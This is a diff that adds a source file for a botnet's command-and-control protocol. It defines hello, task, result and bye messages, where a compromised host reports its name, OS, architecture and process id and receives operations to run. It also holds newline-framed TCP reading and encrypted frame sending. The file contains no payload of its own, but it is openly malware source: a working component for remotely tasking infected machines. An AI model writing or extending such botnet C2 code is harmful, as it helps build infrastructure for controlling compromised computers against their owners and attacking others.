@@ -1,0 +1,128 @@
+namespace botnet;
+
+/// Wire message for the C2 protocol. One JSON object per line ("NDJSON").
+/// Tags are snake_case: hello, task, result, bye.
+@derive(std.Json, std.Eq, std.Show)
+@std.Json(tag: "kind", rename_all: "snake_case")
+pub enum Message {
+    Hello { id: str, host: str, os: str, arch: str, pid: u64 },
+    Task { id: u64, op: str, arg: str, data: str = "" },
+    Result { id: u64, ok: bool, output: str, data: str = "" },
+    Bye,
+}
+
+/// Raised when the peer closes the stream between frames.
+pub struct Eof {}
+
+pub fn encode_line(msg: Message) -> str {
+    let s = std.json.encode<Message>(msg)
+    s.push("\n")
+    s
+}
+
+pub fn send_message(fd: std.os.Fd, msg: Message) needs { std.sys.Net } fails { std.sys.IoError } {
+    std.sys.Net.send(fd, std.bytes.of_str(encode_line(msg)))?
+}
+
+pub fn find_newline(bs: [u8]) -> Option<u64> {
+    for i in 0..bs.len() {
+        if bs[i] == 10u8 { return .Some(i) }
+    }
+    .None
+}
+
+pub fn to_hex(v: [u8]) -> str {
+    std.enc.hex_str(v)
+}
+
+pub fn from_hex(s: str) -> Vec<u8> fails { std.Malformed } {
+    std.enc.hex_decode_vec(s)?
+}
+
+/// Splits one space-delimited word off the front of `s` (input trimmed first).
+/// Returns the word and the trimmed remainder (empty when no space).
+pub fn split_word(s: str) -> (str, str) {
+    let t = s.trim()
+    let found: Option<u64> = try { .Some(t.find(" ")?) } catch { std.NotFound { .. } => .None }
+    match found {
+        .Some(i) => {
+            let head = t[0..i].clone()
+            let tail = t[i + 1..].trim().clone()
+            (head, tail)
+        }
+        .None => (t.clone(), ""),
+    }
+}
+
+/// Blocking newline-delimited frame reader over a TCP socket.
+/// Owns the file descriptor: `close` consumes the connection.
+pub struct LineConn {
+    fd: std.os.Fd,
+    buf: std.bytes.Bytes,
+}
+
+pub fn LineConn.new(move fd: std.os.Fd) -> LineConn {
+    LineConn { fd, buf: std.bytes.Bytes.new() }
+}
+
+pub fn LineConn.raw(c: LineConn) -> i32 {
+    c.fd.borrow().raw_fd()
+}
+
+pub fn LineConn.read_line(mut c: LineConn) -> str needs { std.sys.Net } fails { std.sys.IoError, std.Malformed, Eof } {
+    loop {
+        match find_newline(c.buf.view_of()) {
+            .Some(pos) => {
+                let line = c.buf.to_str_range(0, pos)?
+                c.buf.consume(pos + 1)
+                return line
+            }
+            .None => {
+                let n = std.sys.Net.recv_upto(c.fd, mut c.buf, 16384)?
+                if n == 0 { fail Eof {} }
+            }
+        }
+    }
+}
+
+pub fn LineConn.close(move c: LineConn) needs { std.sys.Net } {
+    let LineConn { fd, .. } = move c
+    std.sys.Net.close_quiet(move fd)
+}
+
+/// Parses the listen/dial endpoint: a literal `ip:port` (or `[v6]:port`).
+pub fn parse_addr(text: str) -> std.sys.SocketAddr fails { std.Malformed } {
+    std.sys.SocketAddr.parse(text)?
+}
+
+/// Sends one raw line plus a newline (handshake lines and secure frames).
+pub fn send_line(fd: std.os.Fd, line: str) needs { std.sys.Net } fails { std.sys.IoError } {
+    let wire = line.clone()
+    wire.push("\n")
+    std.sys.Net.send(fd, std.bytes.of_str(wire))?
+}
+
+/// Encodes `msg` as bare JSON, encrypts it into one secure frame, sends frame + newline.
+/// False on crypto or socket error; the caller drops the connection.
+pub fn send_message_secure(fd: std.os.Fd, mut ch: secure.SecureChannel, msg: Message) -> bool needs { std.sys.Net } {
+    let body = std.json.encode<Message>(msg)
+    let frame = match ch.encrypt_frame(body) {
+        .Ok(f) => f,
+        .Err(_) => return false,
+    }
+    let sent: bool = try { send_line(fd, frame)?; true } catch { std.sys.IoError { .. } => false }
+    sent
+}
+
+/// Splits `s` at the first occurrence of `sep`: (head, tail). Tail is "" when absent.
+pub fn split_on(s: str, sep: str) -> (str, str) {
+    let found: Option<u64> = try { .Some(s.find(sep)?) } catch { std.NotFound { .. } => .None }
+    match found {
+        .Some(i) => {
+            let head = s[0..i].clone()
+            let tail = s[i + sep.len()..].clone()
+            (head, tail)
+        }
+        .None => (s.clone(), ""),
+    }
+}
